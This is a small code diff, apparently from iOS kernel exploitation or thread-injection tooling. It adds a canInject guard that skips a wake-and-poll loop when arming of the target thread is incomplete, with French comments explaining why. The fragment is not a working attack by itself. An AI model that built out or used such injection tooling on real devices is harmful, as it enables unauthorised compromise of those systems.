@@ -2306,6 +2306,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 int delivered = 0;
                 uint64_t w550 = 0, sigw2[2] = {0, 0};
                 int have550 = 0, haveSigw = 0;
+                // v202 : passe a NO si l'armement est incomplet, ce qui
+                // saute la boucle de reveil (sinon le poll lirait un
+                // siglist deja remis a zero et conclurait a une livraison).
+                BOOL canInject = YES;
 
                 // ---------- 4) armement du fil retenu ----------
                 if (inject && bU != 0 && safe(bNeon)) {
@@ -2463,7 +2467,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
                 CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
                 int nextPoll = 0;
-                while (CFAbsoluteTimeGetCurrent() - tWake < 60.0) {
+                while (canInject &&
+                       CFAbsoluteTimeGetCurrent() - tWake < 60.0) {
                     notify_post(wakeNames[wakeIndex++ % wakeCount]);
                     wakePosts++;
                     usleep(200000);
